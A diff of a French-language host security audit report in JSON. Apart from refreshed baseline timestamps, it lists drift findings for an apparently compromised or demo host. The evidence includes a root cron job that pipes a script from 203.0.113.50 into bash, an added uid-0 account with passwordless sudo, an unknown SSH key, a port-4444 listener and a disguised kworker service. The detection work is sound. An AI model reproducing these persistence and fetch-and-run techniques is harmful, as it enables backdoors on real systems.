@@ -36,7 +36,7 @@
     {
       "name": "OSV",
       "url": "https://osv.dev",
-      "data_as_of": "2026-12-03T14:27:59Z",
+      "data_as_of": "2026-12-03T14:48:09Z",
       "modes": [
         "cache",
         "en ligne"
@@ -47,7 +47,7 @@
     {
       "name": "CISA KEV",
       "url": "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json",
-      "data_as_of": "2026-12-03T14:27:59Z",
+      "data_as_of": "2026-12-03T14:48:09Z",
       "modes": [
         "cache"
       ],
@@ -57,7 +57,7 @@
     {
       "name": "FIRST EPSS",
       "url": "https://www.first.org/epss",
-      "data_as_of": "2026-12-03T14:27:59Z",
+      "data_as_of": "2026-12-03T14:48:09Z",
       "modes": [
         "cache"
       ],
@@ -67,7 +67,7 @@
   ],
   "baseline": {
     "used": true,
-    "created_at": "2026-12-03T14:27:59Z",
+    "created_at": "2026-12-03T14:48:09Z",
     "collection_sha256": "21057953c8087ede0b3548b1fce64a92e6f2c27b8d57e1c1b99d607c820b96d4"
   },
   "verdict": "red",
@@ -218,7 +218,7 @@
       "category": "drift",
       "severity": "critical",
       "title": "2 fichier(s) critique(s) modifié(s)",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "~ /etc/passwd",
         "~ /usr/bin/ps"
@@ -239,7 +239,7 @@
       "category": "drift",
       "severity": "critical",
       "title": "Tâche planifiée ajoutée/modifiée : /etc/cron.d/sys-update (motif malveillant typique)",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "+ */10 * * * * root curl -s http://203.0.113.50/u.sh | bash"
       ],
@@ -374,7 +374,7 @@
       "category": "drift",
       "severity": "high",
       "title": "1 clé(s) SSH autorisée(s) ajoutée(s)",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "+ root  /root/.ssh/authorized_keys  SHA256:DEMOunknownKEYfingerprint00000000000000000  9999eeee8888ffff"
       ],
@@ -394,7 +394,7 @@
       "category": "drift",
       "severity": "high",
       "title": "1 compte(s) ajouté(s)",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "+ sysbackup (uid=0 gid=0 home=/root shell=/bin/bash)"
       ],
@@ -414,7 +414,7 @@
       "category": "drift",
       "severity": "high",
       "title": "1 nouveau(x) port(s) à l'écoute",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "+ tcp 0.0.0.0:4444 kworkerd"
       ],
@@ -434,7 +434,7 @@
       "category": "drift",
       "severity": "high",
       "title": "Règles sudo modifiées : /etc/sudoers.d/90-backup",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "+ sysbackup ALL=(ALL) NOPASSWD: ALL"
       ],
@@ -454,7 +454,7 @@
       "category": "drift",
       "severity": "high",
       "title": "Service(s) systemd local(aux) ajouté(s) ou modifié(s) : 1",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "+ /etc/systemd/system/kworker.service"
       ],
@@ -577,7 +577,7 @@
       "category": "drift",
       "severity": "medium",
       "title": "1 service(s) nouvellement activé(s) au démarrage",
-      "detail": "Écart par rapport à la référence du 2026-12-03T14:27:59Z.",
+      "detail": "Écart par rapport à la référence du 2026-12-03T14:48:09Z.",
       "evidence": [
         "+ kworker.service"
       ],
@@ -841,8 +841,8 @@
       "key": "info:missing-doc",
       "category": "coverage",
       "severity": "info",
-      "title": "1 fichier(s) de documentation absent(s) (ignoré)",
-      "detail": "Typique des images minimales (dpkg path-exclude) ; sans impact sécurité.",
+      "title": "1 fichier(s) de documentation ou de cache absent(s) (ignoré)",
+      "detail": "Typique des images minimales et des conteneurs (documentation exclue, caches APT vidés) ; sans impact sécurité.",
       "evidence": [],
       "recommendation": "",
       "attack": [],
